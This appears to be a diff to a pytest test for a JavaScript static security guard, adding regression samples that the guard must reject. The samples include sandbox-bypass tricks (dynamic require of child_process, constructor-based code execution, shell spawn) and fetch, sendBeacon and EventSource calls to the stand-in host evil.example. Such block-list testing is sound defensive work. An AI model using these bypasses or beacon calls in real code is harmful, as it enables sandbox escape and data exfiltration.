@@ -607,6 +607,18 @@ def test_p2_ec02_js_scene_static_guard_and_style_dispatch() -> None:
         "const s = { background: \"url('https://evil.example/bg.png')\" };",
         "Bun.spawn(['sh']);",
         "const f = globalThis['fetch']('https://evil.example');",
+        # Zero-Trust audit bypass regressions: dynamic require, prototype RCE, beacons, JSX URLs.
+        "const r = require('child_' + 'process');",
+        "const fn = [].constructor.constructor('return 1')();",
+        "const g = globalThis.process;",
+        "navigator.sendBeacon('https://evil.example', 'x');",
+        "const es = new EventSource('https://evil.example');",
+        "const w = new Worker('w.js');",
+        "document.write('<p>x</p>');",
+        "self['fetch']('https://evil.example');",
+        '<img src={"https://evil.example/a.png"} />',
+        "<Img src={`https://evil.example/a.png`} />",
+        '<Video src="https://evil.example/v.mp4" />',
     ]
     for sample in forbidden_js_samples:
         with pytest.raises(StaticGuardError):
